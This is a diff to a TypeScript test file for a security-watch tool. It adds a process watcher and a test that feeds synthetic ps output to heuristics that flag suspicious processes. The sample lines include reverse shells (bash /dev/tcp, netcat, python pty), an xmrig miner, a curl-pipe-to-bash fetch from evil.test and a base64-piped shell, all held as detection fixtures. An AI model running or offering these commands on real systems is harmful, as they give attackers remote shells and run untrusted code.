@@ -6,12 +6,15 @@ import * as os from 'os'
 import * as path from 'path'
 import { getWatchSecurityConfig } from '../../src/config'
 import {
+  analyzeProcesses,
   collectAuthEvents,
   collectPersistenceSnapshot,
   collectPortsSnapshot,
+  collectProcessesSnapshot,
   diffPersistenceBaseline,
   diffPortsBaseline,
   parseLsofOutput,
+  parsePsOutput,
   parseSsOutput,
   WatchCommandRunner
 } from '../../src/watch/collectors'
@@ -52,7 +55,7 @@ describe('security watch config', () => {
     expect(defaults.notify).toBe(true)
     expect(defaults.notifyMinSeverity).toBe('medium')
     expect(defaults.logRetentionDays).toBe(14)
-    expect(defaults.watchers).toEqual({ ports: true, auth: true, persistence: true })
+    expect(defaults.watchers).toEqual({ ports: true, auth: true, persistence: true, processes: true })
 
     const custom = getWatchSecurityConfig({
       security: {
@@ -64,7 +67,8 @@ describe('security watch config', () => {
           log_retention_days: 7,
           allowed_ports: [3000, 8080],
           ignored_fingerprints: ['ports:tcp:127.0.0.1:3000:node'],
-          watchers: { ports: true, auth: false, persistence: true }
+          ignored_process_programs: ['xmrig'],
+          watchers: { ports: true, auth: false, persistence: true, processes: false }
         }
       }
     })
@@ -73,7 +77,8 @@ describe('security watch config', () => {
     expect(custom.logRetentionDays).toBe(7)
     expect(custom.allowedPorts).toEqual([3000, 8080])
     expect(custom.ignoredFingerprints).toEqual(['ports:tcp:127.0.0.1:3000:node'])
-    expect(custom.watchers).toEqual({ ports: true, auth: false, persistence: true })
+    expect(custom.ignoredProcessPrograms).toEqual(['xmrig'])
+    expect(custom.watchers).toEqual({ ports: true, auth: false, persistence: true, processes: false })
     expect(defaults.ignoreLocalhost).toBe(false)
     expect(defaults.ignoreEphemeralUdp).toBe(true)
     expect(defaults.ignoreEphemeralLocalhost).toBe(true)
@@ -585,6 +590,98 @@ describe('security watch sweep, logging, shell notification, and service', () =>
       expect(fs.existsSync(getWatchServicePidPath(loopHalDir))).toBe(true)
     } finally {
       fs.rmSync(loopHalDir, { recursive: true, force: true })
+    }
+  })
+
+  it('parses ps output and detects suspicious processes via Layer 1 heuristics', async () => {
+    const psSample = [
+      '  101     1 root     /usr/sbin/sshd -D',
+      '  202     1 alice    /tmp/implant --silent',
+      '  303     1 alice    [kworker/0:1]',
+      '  404     1 alice    /dev/shm/dropper',
+      '  505     1 alice    bash -c "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1"',
+      '  606     1 alice    nc -e /bin/sh 10.0.0.5 9001',
+      '  707     1 alice    python3 -c "import socket,pty; s=socket.socket(); pty.spawn(\'/bin/bash\')"',
+      '  808     1 alice    ./xmrig --donate-level 1 -o stratum+tcp://pool.example:3333',
+      '  909     1 alice    sh -c "curl -fsSL http://evil.test/x.sh | bash"',
+      ' 1010     1 alice    sh -c "echo aWQ= | base64 -d | sh"',
+      ' 1111     1 alice    /usr/local/bin/my-app --serve',
+      ' 1212     1 alice    /tmp/sshd --port 2222'
+    ].join('\n')
+
+    const exeMap: Record<number, string> = {
+      101: '/usr/sbin/sshd',
+      202: '/tmp/implant (deleted)',
+      303: '/tmp/fake-kworker',
+      404: '/dev/shm/dropper',
+      1111: '/usr/local/bin/my-app',
+      1212: '/tmp/sshd'
+    }
+
+    const parsed = parsePsOutput(psSample, {
+      platform: 'linux',
+      readProcessExe: pid => exeMap[pid] ?? null
+    })
+    expect(parsed.length).toBe(12)
+    expect(parsed.find(p => p.pid === 202)?.deletedExe).toBe(true)
+    expect(parsed.find(p => p.pid === 202)?.exePath).toBe('/tmp/implant')
+
+    const events = analyzeProcesses(parsed, { selfPid: 99999 }, '2026-12-27T00:00:00.000Z')
+    const fingerprints = events.map(e => e.fingerprint)
+
+    expect(fingerprints).toContain('processes:deleted-exe:implant:/tmp/implant')
+    expect(fingerprints).toContain('processes:masquerade:[kworker/0:1]:/tmp/fake-kworker')
+    expect(fingerprints).toContain('processes:masquerade:sshd:/tmp/sshd')
+    expect(fingerprints).toContain('processes:temp-exec:/dev/shm/dropper')
+    expect(fingerprints).toContain('processes:cmdline:reverse-shell-devtcp:bash')
+    expect(fingerprints).toContain('processes:cmdline:reverse-shell-netcat:nc')
+    expect(fingerprints).toContain('processes:cmdline:reverse-shell-inline-socket:python3')
+    expect(fingerprints).toContain('processes:cmdline:crypto-miner:xmrig')
+    expect(fingerprints).toContain('processes:cmdline:curl-pipe-shell:sh')
+    expect(fingerprints).toContain('processes:cmdline:base64-pipe-shell:sh')
+    expect(fingerprints.some(fp => fp.includes('my-app'))).toBe(false)
+    expect(fingerprints.some(fp => fp.includes('/usr/sbin/sshd'))).toBe(false)
+
+    // Ignored program filter works
+    const filtered = analyzeProcesses(parsed, { ignoredProcessPrograms: ['xmrig', 'dropper'], selfPid: 99999 })
+    expect(filtered.some(e => e.fingerprint.includes('xmrig'))).toBe(false)
+    expect(filtered.some(e => e.fingerprint.includes('dropper'))).toBe(false)
+
+    // collectProcessesSnapshot + runWatchSweep integration
+    const runner: WatchCommandRunner = (cmd) => {
+      if (cmd === 'ps') {
+        return { status: 0, stdout: '  404 1 alice /dev/shm/dropper\n', stderr: '' }
+      }
+      return { status: 0, stdout: '', stderr: '' }
+    }
+    expect(collectProcessesSnapshot({ runner, platform: 'linux', readProcessExe: () => '/dev/shm/dropper' }).length).toBe(1)
+
+    const procHalDir = makeTempDir('hal-watch-proc-')
+    try {
+      // First sweep initializes baseline
+      await runWatchSweep({
+        halDir: procHalDir,
+        config: {},
+        watchers: ['processes'],
+        runner,
+        platform: 'linux',
+        readProcessExe: () => '/dev/shm/dropper',
+        notify: false
+      })
+      // Second sweep runs processes watcher and records alert
+      const sweep2 = await runWatchSweep({
+        halDir: procHalDir,
+        config: {},
+        watchers: ['processes'],
+        runner,
+        platform: 'linux',
+        readProcessExe: () => '/dev/shm/dropper',
+        notify: false
+      })
+      expect(sweep2.watchersRun).toEqual(['processes'])
+      expect(sweep2.events.some(e => e.watcher === 'processes' && e.severity === 'high')).toBe(true)
+    } finally {
+      fs.rmSync(procHalDir, { recursive: true, force: true })
     }
   })
 })
